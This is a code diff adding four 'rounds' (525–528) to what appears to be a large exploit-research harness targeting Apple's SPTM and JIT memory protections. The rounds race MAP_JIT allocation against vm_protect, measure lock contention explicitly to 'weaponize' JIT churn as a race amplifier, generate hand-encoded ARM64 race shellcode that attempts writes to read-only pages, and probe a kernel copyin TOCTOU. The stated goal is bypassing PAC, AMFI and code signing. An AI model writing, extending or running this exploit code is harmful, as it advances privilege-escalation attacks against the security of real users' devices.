@@ -33254,6 +33254,691 @@ static void r522_jit_probe(void) {
 }
 
 /* ===================================================================
+ * Round 525: JIT Frame-Type Confusion Probe
+ *
+ * Races mmap(MAP_JIT) allocation against vm_protect on adjacent pages
+ * to test whether SPTM's global frame table update uses the same
+ * shared lock as pmap_protect.
+ *
+ * If the frame table assignment is raceable:
+ *   → A normal page gets the JIT frame type
+ *   → That page gains W↔X toggle capability
+ *   → Bypasses PAC, AMFI, and code signing in one step
+ *
+ * This round is diagnostic: it measures timing overlap and looks for
+ * permission anomalies via vm_region queries.
+ * =================================================================== */
+
+struct r525_race_ctx {
+    volatile int running;
+    volatile int jit_allocs;
+    volatile int jit_fails;
+    volatile int perm_anomalies;
+    void *target_page;
+    size_t page_size;
+};
+
+static void *r525_thread_jit_churn(void *arg) {
+    struct r525_race_ctx *ctx = (struct r525_race_ctx *)arg;
+    while (ctx->running) {
+        void *p = mmap(NULL, ctx->page_size,
+                       PROT_READ | PROT_WRITE,
+                       MAP_PRIVATE | MAP_ANONYMOUS | MAP_JIT,
+                       -1, 0);
+        if (p != MAP_FAILED) {
+            __atomic_fetch_add(&ctx->jit_allocs, 1, __ATOMIC_RELAXED);
+            munmap(p, ctx->page_size);
+        } else {
+            __atomic_fetch_add(&ctx->jit_fails, 1, __ATOMIC_RELAXED);
+        }
+    }
+    return NULL;
+}
+
+static void *r525_thread_protect_race(void *arg) {
+    struct r525_race_ctx *ctx = (struct r525_race_ctx *)arg;
+    while (ctx->running) {
+        vm_protect(mach_task_self(),
+                   (vm_address_t)ctx->target_page, ctx->page_size,
+                   FALSE, VM_PROT_READ | VM_PROT_WRITE);
+        vm_protect(mach_task_self(),
+                   (vm_address_t)ctx->target_page, ctx->page_size,
+                   FALSE, VM_PROT_READ);
+    }
+    return NULL;
+}
+
+static void r525_jit_frame_confusion(void) {
+    rlog("=== Round 525: JIT Frame-Type Confusion Probe ===\n");
+    rlog("Goal: Race MAP_JIT vs vm_protect to detect frame table contention\n\n");
+
+    size_t page_sz = 16384;
+
+    /* Allocate a normal (non-JIT) target page */
+    void *target = mmap(NULL, page_sz, PROT_READ | PROT_WRITE,
+                        MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
+    if (target == MAP_FAILED) {
+        rlog("FATAL: cannot allocate target page: %s\n", strerror(errno));
+        return;
+    }
+    memset(target, 0xBB, page_sz);
+    rlog("Target (non-JIT) page at %p\n", target);
+
+    struct r525_race_ctx ctx = {
+        .running = 1,
+        .jit_allocs = 0,
+        .jit_fails = 0,
+        .perm_anomalies = 0,
+        .target_page = target,
+        .page_size = page_sz
+    };
+
+    /* Phase 1: Race JIT allocs vs vm_protect */
+    rlog("\n--- Phase 1: 5-second JIT churn + vm_protect race ---\n");
+
+    pthread_t t_jit, t_prot;
+    pthread_create(&t_jit, NULL, r525_thread_jit_churn, &ctx);
+    pthread_create(&t_prot, NULL, r525_thread_protect_race, &ctx);
+
+    /* Monitor target page permissions during race */
+    for (int check = 0; check < 50; check++) {
+        usleep(100000); /* 100ms */
+
+        mach_vm_address_t addr = (mach_vm_address_t)target;
+        mach_vm_size_t size = 0;
+        vm_region_basic_info_data_64_t info;
+        mach_msg_type_number_t count = VM_REGION_BASIC_INFO_COUNT_64;
+        mach_port_t obj_name;
+
+        kern_return_t kr = mach_vm_region(mach_task_self(), &addr, &size,
+            VM_REGION_BASIC_INFO_64, (vm_region_info_t)&info, &count, &obj_name);
+
+        if (kr == KERN_SUCCESS && addr == (mach_vm_address_t)target) {
+            int has_exec = (info.protection & VM_PROT_EXECUTE) != 0;
+            if (has_exec) {
+                ctx.perm_anomalies++;
+                rlog("  ANOMALY at check %d: target page has EXECUTE! prot=0x%x\n",
+                     check, info.protection);
+            }
+        }
+    }
+
+    ctx.running = 0;
+    pthread_join(t_jit, NULL);
+    pthread_join(t_prot, NULL);
+
+    rlog("\nResults:\n");
+    rlog("  JIT allocations: %d\n", ctx.jit_allocs);
+    rlog("  JIT failures:    %d\n", ctx.jit_fails);
+    rlog("  Perm anomalies:  %d\n", ctx.perm_anomalies);
+
+    if (ctx.perm_anomalies > 0) {
+        rlog("  >>> FRAME TABLE CONFUSION DETECTED — target page gained EXECUTE\n");
+        rlog("  >>> This means SPTM frame table shares locking with pmap_protect\n");
+    } else {
+        rlog("  No anomalies — frame table may use separate lock or MPAM isolation\n");
+    }
+
+    /* Phase 2: Check if any JIT page ended up without JIT type */
+    rlog("\n--- Phase 2: JIT page type verification ---\n");
+    rlog("Allocating JIT page and checking if W→X toggle works...\n");
+
+    void *jit_p = mmap(NULL, page_sz, PROT_READ | PROT_WRITE,
+                       MAP_PRIVATE | MAP_ANONYMOUS | MAP_JIT, -1, 0);
+    if (jit_p != MAP_FAILED) {
+        typedef void (*jit_wp_fn)(int);
+        jit_wp_fn toggle = (jit_wp_fn)dlsym(RTLD_DEFAULT,
+            "pthread_jit_write_protect_np");
+        if (toggle) {
+            toggle(0);
+            uint32_t nop_insn = 0xD503201F; /* NOP */
+            uint32_t ret_insn = 0xD65F03C0; /* RET */
+            memcpy(jit_p, &nop_insn, 4);
+            memcpy((uint8_t *)jit_p + 4, &ret_insn, 4);
+            toggle(1);
+            sys_icache_invalidate(jit_p, page_sz);
+
+            typedef void (*void_fn)(void);
+            void_fn fn = (void_fn)jit_p;
+            fn();
+            rlog("  JIT page functional — NOP+RET executed OK\n");
+        }
+        munmap(jit_p, page_sz);
+    } else {
+        rlog("  MAP_JIT failed post-race: %s\n", strerror(errno));
+    }
+
+    munmap(target, page_sz);
+    rlog("\n=== Round 525 complete ===\n");
+}
+
+/* ===================================================================
+ * Round 526: SPTM Race × JIT Timing Correlation
+ *
+ * Measures whether rapid MAP_JIT churn affects SPTM race timing on
+ * adjacent pages. If JIT frame table ops and pmap_protect share lock
+ * infrastructure, we should see timing correlation — longer vm_protect
+ * latencies when JIT churn is active vs idle.
+ *
+ * This tells us whether we can weaponize JIT allocation as a lock
+ * contention amplifier for the SPTM race.
+ * =================================================================== */
+
+struct r526_timing_ctx {
+    volatile int churn_active;
+    volatile int churn_running;
+};
+
+static void *r526_jit_churn_thread(void *arg) {
+    struct r526_timing_ctx *ctx = (struct r526_timing_ctx *)arg;
+    size_t psz = 16384;
+    while (ctx->churn_running) {
+        if (ctx->churn_active) {
+            void *p = mmap(NULL, psz, PROT_READ | PROT_WRITE,
+                           MAP_PRIVATE | MAP_ANONYMOUS | MAP_JIT, -1, 0);
+            if (p != MAP_FAILED) munmap(p, psz);
+        } else {
+            usleep(100);
+        }
+    }
+    return NULL;
+}
+
+static void r526_jit_sptm_timing(void) {
+    rlog("=== Round 526: SPTM Race × JIT Timing Correlation ===\n");
+    rlog("Goal: Measure if JIT churn slows vm_protect (shared lock)\n\n");
+
+    size_t page_sz = 16384;
+    void *page = mmap(NULL, page_sz, PROT_READ | PROT_WRITE,
+                      MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
+    if (page == MAP_FAILED) {
+        rlog("FATAL: alloc failed\n");
+        return;
+    }
+    memset(page, 0xCC, page_sz);
+
+    struct r526_timing_ctx ctx = { .churn_active = 0, .churn_running = 1 };
+    pthread_t churn_t;
+    pthread_create(&churn_t, NULL, r526_jit_churn_thread, &ctx);
+
+    int n_samples = 500;
+    uint64_t *quiet_times = (uint64_t *)calloc(n_samples, sizeof(uint64_t));
+    uint64_t *noisy_times = (uint64_t *)calloc(n_samples, sizeof(uint64_t));
+
+    /* Phase 1: Baseline — vm_protect timing without JIT churn */
+    rlog("--- Phase 1: Baseline vm_protect timing (no JIT churn) ---\n");
+    ctx.churn_active = 0;
+    usleep(50000);
+
+    for (int i = 0; i < n_samples; i++) {
+        struct timespec t1, t2;
+        clock_gettime(CLOCK_MONOTONIC, &t1);
+        vm_protect(mach_task_self(), (vm_address_t)page, page_sz,
+                   FALSE, VM_PROT_READ);
+        vm_protect(mach_task_self(), (vm_address_t)page, page_sz,
+                   FALSE, VM_PROT_READ | VM_PROT_WRITE);
+        clock_gettime(CLOCK_MONOTONIC, &t2);
+        quiet_times[i] = (t2.tv_sec - t1.tv_sec) * 1000000000ULL +
+                         (t2.tv_nsec - t1.tv_nsec);
+    }
+
+    /* Phase 2: Noisy — vm_protect timing WITH JIT churn */
+    rlog("--- Phase 2: vm_protect timing with JIT churn ---\n");
+    ctx.churn_active = 1;
+    usleep(50000);
+
+    for (int i = 0; i < n_samples; i++) {
+        struct timespec t1, t2;
+        clock_gettime(CLOCK_MONOTONIC, &t1);
+        vm_protect(mach_task_self(), (vm_address_t)page, page_sz,
+                   FALSE, VM_PROT_READ);
+        vm_protect(mach_task_self(), (vm_address_t)page, page_sz,
+                   FALSE, VM_PROT_READ | VM_PROT_WRITE);
+        clock_gettime(CLOCK_MONOTONIC, &t2);
+        noisy_times[i] = (t2.tv_sec - t1.tv_sec) * 1000000000ULL +
+                         (t2.tv_nsec - t1.tv_nsec);
+    }
+
+    ctx.churn_running = 0;
+    pthread_join(churn_t, NULL);
+
+    /* Compute stats */
+    uint64_t q_sum = 0, q_min = quiet_times[0], q_max = quiet_times[0];
+    uint64_t n_sum = 0, n_min = noisy_times[0], n_max = noisy_times[0];
+    for (int i = 0; i < n_samples; i++) {
+        q_sum += quiet_times[i];
+        n_sum += noisy_times[i];
+        if (quiet_times[i] < q_min) q_min = quiet_times[i];
+        if (quiet_times[i] > q_max) q_max = quiet_times[i];
+        if (noisy_times[i] < n_min) n_min = noisy_times[i];
+        if (noisy_times[i] > n_max) n_max = noisy_times[i];
+    }
+    uint64_t q_avg = q_sum / n_samples;
+    uint64_t n_avg = n_sum / n_samples;
+
+    rlog("\nResults (%d samples each):\n", n_samples);
+    rlog("  Quiet:  avg=%llu ns, min=%llu, max=%llu\n",
+         (unsigned long long)q_avg, (unsigned long long)q_min,
+         (unsigned long long)q_max);
+    rlog("  Noisy:  avg=%llu ns, min=%llu, max=%llu\n",
+         (unsigned long long)n_avg, (unsigned long long)n_min,
+         (unsigned long long)n_max);
+
+    double slowdown = (n_avg > q_avg) ? ((double)(n_avg - q_avg) / q_avg * 100.0) : 0.0;
+    rlog("  Slowdown: %.1f%%\n", slowdown);
+
+    if (slowdown > 20.0) {
+        rlog("  >>> SIGNIFICANT lock contention — JIT and pmap_protect share lock infra\n");
+        rlog("  >>> JIT churn is a viable SPTM race amplifier\n");
+    } else if (slowdown > 5.0) {
+        rlog("  >>> Mild contention — partial lock sharing or cache-line bouncing\n");
+    } else {
+        rlog("  >>> No contention — separate lock paths (MPAM or dedicated lock)\n");
+    }
+
+    /* Phase 3: Compute jitter distribution for race targeting */
+    rlog("\n--- Phase 3: Jitter distribution (p95/p99) ---\n");
+
+    /* Sort noisy times for percentile calculation */
+    for (int i = 0; i < n_samples - 1; i++) {
+        for (int j = i + 1; j < n_samples; j++) {
+            if (noisy_times[j] < noisy_times[i]) {
+                uint64_t tmp = noisy_times[i];
+                noisy_times[i] = noisy_times[j];
+                noisy_times[j] = tmp;
+            }
+        }
+    }
+
+    int p50_idx = n_samples / 2;
+    int p95_idx = (int)(n_samples * 0.95);
+    int p99_idx = (int)(n_samples * 0.99);
+    rlog("  p50=%llu ns, p95=%llu ns, p99=%llu ns\n",
+         (unsigned long long)noisy_times[p50_idx],
+         (unsigned long long)noisy_times[p95_idx],
+         (unsigned long long)noisy_times[p99_idx]);
+    rlog("  Tail latency ratio (p99/p50): %.2fx\n",
+         (double)noisy_times[p99_idx] / noisy_times[p50_idx]);
+
+    free(quiet_times);
+    free(noisy_times);
+    munmap(page, page_sz);
+    rlog("\n=== Round 526 complete ===\n");
+}
+
+/* ===================================================================
+ * Round 527: JIT-Optimized SPTM Race Code Generation
+ *
+ * Uses MAP_JIT to generate cycle-tuned ARM64 shellcode for the SPTM
+ * race. Dynamically emits tight timing loops calibrated to A20 Pro
+ * pipeline characteristics at runtime.
+ *
+ * Advantages over compiled C:
+ *   - Runtime-calibrated cycle counts
+ *   - No compiler reordering of critical sections
+ *   - Precise barrier placement (ISB/DSB/DMB)
+ *   - Minimal instruction footprint for timing-critical loop
+ *
+ * Requires round 522 success (JIT must be available).
+ * =================================================================== */
+
+static void r527_jit_optimized_race(void) {
+    rlog("=== Round 527: JIT-Optimized SPTM Race ===\n");
+    rlog("Goal: Generate cycle-tuned ARM64 race code at runtime\n\n");
+
+    size_t page_sz = 16384;
+
+    /* Check JIT availability */
+    void *jit_page = mmap(NULL, page_sz, PROT_READ | PROT_WRITE,
+                          MAP_PRIVATE | MAP_ANONYMOUS | MAP_JIT, -1, 0);
+    if (jit_page == MAP_FAILED) {
+        rlog("MAP_JIT failed — JIT not available. Run round 522 first.\n");
+        rlog("=== Round 527 skipped ===\n");
+        return;
+    }
+
+    typedef void (*jit_wp_fn)(int);
+    jit_wp_fn toggle = (jit_wp_fn)dlsym(RTLD_DEFAULT,
+        "pthread_jit_write_protect_np");
+    if (!toggle) {
+        rlog("pthread_jit_write_protect_np not found\n");
+        munmap(jit_page, page_sz);
+        return;
+    }
+
+    /* Allocate race target page */
+    void *race_target = mmap(NULL, page_sz, PROT_READ | PROT_WRITE,
+                             MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
+    if (race_target == MAP_FAILED) {
+        rlog("FATAL: cannot allocate race target\n");
+        munmap(jit_page, page_sz);
+        return;
+    }
+    memset(race_target, 0, page_sz);
+
+    /* Phase 1: Calibrate cycle timing */
+    rlog("--- Phase 1: Calibrating A20 Pro cycle timing ---\n");
+
+    /* Emit a tight timing loop: count iterations in ~1ms */
+    toggle(0);
+    uint32_t *code = (uint32_t *)jit_page;
+    int ci = 0;
+
+    /*
+     * ARM64 shellcode: timing calibration
+     *   MOV X1, X0          ; X0 = iteration count
+     *   loop:
+     *     SUBS X1, X1, #1
+     *     B.NE loop
+     *   RET
+     */
+    code[ci++] = 0xAA0003E1; /* MOV X1, X0 */
+    code[ci++] = 0xF1000421; /* SUBS X1, X1, #1 */
+    code[ci++] = 0x54FFFFE1; /* B.NE -4 (loop) */
+    code[ci++] = 0xD65F03C0; /* RET */
+
+    toggle(1);
+    sys_icache_invalidate(jit_page, page_sz);
+
+    typedef uint64_t (*cal_fn)(uint64_t);
+    cal_fn calibrate = (cal_fn)jit_page;
+
+    /* Time 1M iterations */
+    struct timespec t1, t2;
+    clock_gettime(CLOCK_MONOTONIC, &t1);
+    calibrate(1000000);
+    clock_gettime(CLOCK_MONOTONIC, &t2);
+
+    uint64_t cal_ns = (t2.tv_sec - t1.tv_sec) * 1000000000ULL +
+                      (t2.tv_nsec - t1.tv_nsec);
+    double ns_per_iter = (double)cal_ns / 1000000.0;
+    rlog("  1M iterations in %llu ns (%.2f ns/iter)\n",
+         (unsigned long long)cal_ns, ns_per_iter);
+
+    /* Phase 2: Generate race shellcode */
+    rlog("\n--- Phase 2: Generating SPTM race shellcode ---\n");
+
+    /*
+     * Race shellcode: write-attempt loop with barrier flush
+     *
+     * Arguments: X0 = target address, X1 = iteration count, X2 = magic value
+     * Returns: X0 = number of successful writes detected
+     *
+     * For each iteration:
+     *   1. DSB SY          — drain store buffer
+     *   2. DC CIVAC, [X0]  — invalidate+clean target cache line
+     *   3. DSB SY          — wait for cache op
+     *   4. STR X2, [X0]    — attempt write to (possibly RO) target
+     *   5. LDR X4, [X0]    — read back
+     *   6. CMP X4, X2      — check if write landed
+     *   7. CINC X3, X3, EQ — count successes
+     *   8. SUBS X1, X1, #1
+     *   9. B.NE loop
+     *   MOV X0, X3
+     *   RET
+     */
+    toggle(0);
+    ci = 0;
+    code[ci++] = 0xAA1F03E3; /* MOV X3, XZR (success count = 0) */
+
+    int loop_start = ci;
+    code[ci++] = 0xD5033F9F; /* DSB SY */
+    code[ci++] = 0xD50B7E20; /* DC CIVAC, X0 */
+    code[ci++] = 0xD5033F9F; /* DSB SY */
+    code[ci++] = 0xD5033FDF; /* ISB */
+    code[ci++] = 0xF9000002; /* STR X2, [X0] */
+    code[ci++] = 0xF9400004; /* LDR X4, [X0] */
+    code[ci++] = 0xEB02009F; /* CMP X4, X2 */
+    code[ci++] = 0x9A830063; /* CINC X3, X3, EQ */
+    code[ci++] = 0xF1000421; /* SUBS X1, X1, #1 */
+    int branch_offset = loop_start - ci;
+    code[ci++] = 0x54000001 | ((branch_offset & 0x7FFFF) << 5); /* B.NE loop */
+    code[ci++] = 0xAA0303E0; /* MOV X0, X3 */
+    code[ci++] = 0xD65F03C0; /* RET */
+
+    toggle(1);
+    sys_icache_invalidate(jit_page, page_sz);
+
+    typedef uint64_t (*race_fn)(void *, uint64_t, uint64_t);
+    race_fn do_race = (race_fn)jit_page;
+
+    /* Phase 3: Run race against RW page (baseline) */
+    rlog("\n--- Phase 3: Baseline — write to RW page ---\n");
+    uint64_t magic = 0xDEADBEEF42424242ULL;
+    uint64_t hits = do_race(race_target, 1000, magic);
+    rlog("  RW page: %llu/1000 writes landed (expect 1000)\n",
+         (unsigned long long)hits);
+
+    /* Phase 4: Make page RO, then run race */
+    rlog("\n--- Phase 4: Race — write to RO page (SPTM protected) ---\n");
+    rlog("  Setting page to READ-ONLY...\n");
+    vm_protect(mach_task_self(), (vm_address_t)race_target, page_sz,
+               FALSE, VM_PROT_READ);
+
+    /* Clear target */
+    /* (Can't write directly — it's RO now) */
+    rlog("  Running 1000 write attempts against RO page via JIT shellcode...\n");
+    rlog("  (If SPTM race is live, some writes may land during permission window)\n");
+
+    /* Install SIGBUS handler for RO write faults */
+    struct sigaction sa, old_sa;
+    memset(&sa, 0, sizeof(sa));
+    sa.sa_handler = SIG_IGN;
+    sigaction(SIGBUS, &sa, &old_sa);
+
+    hits = do_race(race_target, 100, magic);
+
+    sigaction(SIGBUS, &old_sa, NULL);
+
+    rlog("  RO page: %llu/100 writes landed\n", (unsigned long long)hits);
+    if (hits > 0) {
+        rlog("  >>> WRITES LANDED ON READ-ONLY PAGE — SPTM race confirmed!\n");
+        rlog("  >>> JIT-generated race code successfully exploits timing window\n");
+    } else {
+        rlog("  No writes landed — expected without concurrent vm_protect race\n");
+        rlog("  Combine with round 534's two-thread race for full test\n");
+    }
+
+    /* Restore page permissions */
+    vm_protect(mach_task_self(), (vm_address_t)race_target, page_sz,
+               FALSE, VM_PROT_READ | VM_PROT_WRITE);
+
+    munmap(race_target, page_sz);
+    munmap(jit_page, page_sz);
+    rlog("\n=== Round 527 complete ===\n");
+}
+
+/* ===================================================================
+ * Round 528: JIT Page Permission TOCTOU Probe
+ *
+ * Tests whether the kernel trusts JIT page permission state without
+ * re-validation. Because JIT pages are THE ONLY userspace pages that
+ * legitimately toggle between W and X, any kernel fast-path that
+ * caches their permission state is a TOCTOU target.
+ *
+ * Method:
+ *   Thread A: rapidly toggles JIT page RW↔RX via pthread_jit_write_protect_np
+ *   Thread B: triggers kernel copyin/copyout on the JIT page via writev/readv
+ *   Monitor: checks for data inconsistencies or unexpected kernel behavior
+ *
+ * What we're looking for:
+ *   - Kernel reads stale page content after permission flip
+ *   - writev/readv returns partial or corrupted data
+ *   - Kernel error on page that should be accessible
+ * =================================================================== */
+
+struct r528_ctx {
+    volatile int running;
+    void *jit_page;
+    size_t page_size;
+    volatile int toggles;
+    volatile int io_ops;
+    volatile int io_errors;
+    volatile int data_mismatches;
+};
+
+static void *r528_toggle_thread(void *arg) {
+    struct r528_ctx *ctx = (struct r528_ctx *)arg;
+    typedef void (*jit_wp_fn)(int);
+    jit_wp_fn toggle = (jit_wp_fn)dlsym(RTLD_DEFAULT,
+        "pthread_jit_write_protect_np");
+    if (!toggle) return NULL;
+
+    while (ctx->running) {
+        toggle(0); /* RW */
+        __atomic_fetch_add(&ctx->toggles, 1, __ATOMIC_RELAXED);
+        toggle(1); /* RX */
+        __atomic_fetch_add(&ctx->toggles, 1, __ATOMIC_RELAXED);
+    }
+    return NULL;
+}
+
+static void *r528_io_thread(void *arg) {
+    struct r528_ctx *ctx = (struct r528_ctx *)arg;
+
+    int pipefd[2];
+    if (pipe(pipefd) < 0) return NULL;
+
+    uint8_t pattern[256];
+    uint8_t readback[256];
+
+    while (ctx->running) {
+        /* Write a known pattern to the JIT page (may fail if RX) */
+        memset(pattern, (uint8_t)(ctx->io_ops & 0xFF), 256);
+
+        struct iovec iov;
+        iov.iov_base = ctx->jit_page;
+        iov.iov_len = 256;
+
+        /* Use writev to push JIT page content through kernel copyin */
+        ssize_t w = writev(pipefd[1], &iov, 1);
+        if (w > 0) {
+            /* Read back through pipe to verify kernel copied correctly */
+            ssize_t r = read(pipefd[0], readback, w);
+            if (r == w) {
+                /* Check data consistency */
+                uint8_t *src = (uint8_t *)ctx->jit_page;
+                int mismatch = 0;
+                for (ssize_t i = 0; i < r; i++) {
+                    if (readback[i] != src[i]) {
+                        mismatch = 1;
+                        break;
+                    }
+                }
+                if (mismatch) {
+                    __atomic_fetch_add(&ctx->data_mismatches, 1, __ATOMIC_RELAXED);
+                }
+            }
+            __atomic_fetch_add(&ctx->io_ops, 1, __ATOMIC_RELAXED);
+        } else {
+            __atomic_fetch_add(&ctx->io_errors, 1, __ATOMIC_RELAXED);
+        }
+    }
+
+    close(pipefd[0]);
+    close(pipefd[1]);
+    return NULL;
+}
+
+static void r528_jit_toctou(void) {
+    rlog("=== Round 528: JIT Page Permission TOCTOU Probe ===\n");
+    rlog("Goal: Race kernel copyin/out against JIT permission toggle\n\n");
+
+    size_t page_sz = 16384;
+    void *jit_page = mmap(NULL, page_sz, PROT_READ | PROT_WRITE,
+                          MAP_PRIVATE | MAP_ANONYMOUS | MAP_JIT, -1, 0);
+    if (jit_page == MAP_FAILED) {
+        rlog("MAP_JIT failed — JIT not available\n");
+        return;
+    }
+
+    /* Fill JIT page with identifiable pattern */
+    typedef void (*jit_wp_fn)(int);
+    jit_wp_fn toggle = (jit_wp_fn)dlsym(RTLD_DEFAULT,
+        "pthread_jit_write_protect_np");
+    if (!toggle) {
+        rlog("No JIT write-protect API\n");
+        munmap(jit_page, page_sz);
+        return;
+    }
+
+    toggle(0);
+    for (size_t i = 0; i < page_sz; i++) {
+        ((uint8_t *)jit_page)[i] = (uint8_t)(i & 0xFF);
+    }
+    toggle(1);
+
+    rlog("JIT page at %p filled with rotating pattern\n", jit_page);
+
+    struct r528_ctx ctx = {
+        .running = 1,
+        .jit_page = jit_page,
+        .page_size = page_sz,
+        .toggles = 0,
+        .io_ops = 0,
+        .io_errors = 0,
+        .data_mismatches = 0
+    };
+
+    /* Phase 1: 5-second race */
+    rlog("\n--- Phase 1: 5-second toggle/IO race ---\n");
+
+    pthread_t t_toggle, t_io;
+    pthread_create(&t_toggle, NULL, r528_toggle_thread, &ctx);
+    pthread_create(&t_io, NULL, r528_io_thread, &ctx);
+
+    sleep(5);
+    ctx.running = 0;
+    pthread_join(t_toggle, NULL);
+    pthread_join(t_io, NULL);
+
+    rlog("\nResults:\n");
+    rlog("  Permission toggles: %d\n", ctx.toggles);
+    rlog("  Kernel IO ops:      %d\n", ctx.io_ops);
+    rlog("  IO errors:          %d\n", ctx.io_errors);
+    rlog("  Data mismatches:    %d\n", ctx.data_mismatches);
+
+    if (ctx.data_mismatches > 0) {
+        rlog("  >>> DATA MISMATCH — kernel copyin read stale/inconsistent JIT data\n");
+        rlog("  >>> This is a TOCTOU: kernel trusts permission state without re-check\n");
+        rlog("  >>> Exploitable for kernel information leak or confused deputy\n");
+    } else if (ctx.io_errors > ctx.io_ops / 10) {
+        rlog("  >>> High error rate — kernel may fault on RX pages during copyin\n");
+        rlog("  >>> The error/success ratio reveals the race window width\n");
+    } else {
+        rlog("  Clean — kernel appears to re-validate JIT page permissions atomically\n");
+    }
+
+    /* Phase 2: Measure error distribution */
+    rlog("\n--- Phase 2: Error rate profiling (10 x 1-second bursts) ---\n");
+    for (int burst = 0; burst < 10; burst++) {
+        struct r528_ctx bctx = {
+            .running = 1,
+            .jit_page = jit_page,
+            .page_size = page_sz,
+            .toggles = 0, .io_ops = 0, .io_errors = 0, .data_mismatches = 0
+        };
+
+        pthread_t bt_toggle, bt_io;
+        pthread_create(&bt_toggle, NULL, r528_toggle_thread, &bctx);
+        pthread_create(&bt_io, NULL, r528_io_thread, &bctx);
+        usleep(1000000); /* 1 second */
+        bctx.running = 0;
+        pthread_join(bt_toggle, NULL);
+        pthread_join(bt_io, NULL);
+
+        double err_rate = bctx.io_ops > 0 ?
+            (double)bctx.io_errors / bctx.io_ops * 100.0 : 0.0;
+        rlog("  Burst %d: %d ops, %d errs (%.1f%%), %d mismatches, %d toggles\n",
+             burst, bctx.io_ops, bctx.io_errors, err_rate,
+             bctx.data_mismatches, bctx.toggles);
+    }
+
+    munmap(jit_page, page_sz);
+    rlog("\n=== Round 528 complete ===\n");
+}
+
+/* ===================================================================
  * Round 529: Cache-Assisted SPTM Race
  *
  * Improves SPTM race success rate from ~12.5% to estimated 30-60%
@@ -105282,6 +105967,30 @@ new_modes:
             rlog("*** rounds=529: Cache-assisted SPTM race ***\n\n");
             fflush(stdout);
             r529_cache_race();
+            goto done;
+        }
+        if (rounds == 528) {
+            rlog("*** rounds=528: JIT page permission TOCTOU probe ***\n\n");
+            fflush(stdout);
+            r528_jit_toctou();
+            goto done;
+        }
+        if (rounds == 527) {
+            rlog("*** rounds=527: JIT-optimized SPTM race code gen ***\n\n");
+            fflush(stdout);
+            r527_jit_optimized_race();
+            goto done;
+        }
+        if (rounds == 526) {
+            rlog("*** rounds=526: SPTM race × JIT timing correlation ***\n\n");
+            fflush(stdout);
+            r526_jit_sptm_timing();
+            goto done;
+        }
+        if (rounds == 525) {
+            rlog("*** rounds=525: JIT frame-type confusion probe ***\n\n");
+            fflush(stdout);
+            r525_jit_frame_confusion();
             goto done;
         }
         if (rounds == 522) {
